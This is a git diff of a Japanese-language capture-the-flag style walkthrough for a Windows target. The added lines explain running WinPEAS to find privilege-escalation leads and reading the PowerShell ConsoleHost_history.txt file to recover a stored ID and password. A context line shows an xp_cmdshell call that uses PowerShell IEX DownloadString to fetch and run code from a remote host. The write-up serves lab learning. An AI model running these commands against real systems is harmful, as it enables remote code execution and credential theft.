@@ -259,7 +259,15 @@ SQL> EXEC xp_cmdshell 'echo IEX(New-Object Net.WebClient).DownloadString("http:/
 
 ## 管理者権限を取得
 
-コマンド履歴の中にID/Passwordがある。
+
+#WinPEAS というツールをvictim上で実行すると、エスカレーションするための各種情報を表示することができる。
+実行結果のうち、赤文字になっている箇所が脆弱性があり、権限昇格できる情報とのこと。
+
+[WinPEASの実行ファイル](https://github.com/carlospolop/PEASS-ng/blob/master/winPEAS/winPEASexe/binaries/x64/Release/winPEASx64.exe)l
+
+実行した結果```C:\Users\sql_svc\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt```が赤文字で表示される。
+
+コマンド履歴の中にID/Passwordがあった。
 ```text
 type C:\Users\sql_svc\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt
 
@@ -292,5 +300,3 @@ b91ccec3305e98240082d4474b848528
 
 
 
-
-#WinPEAS
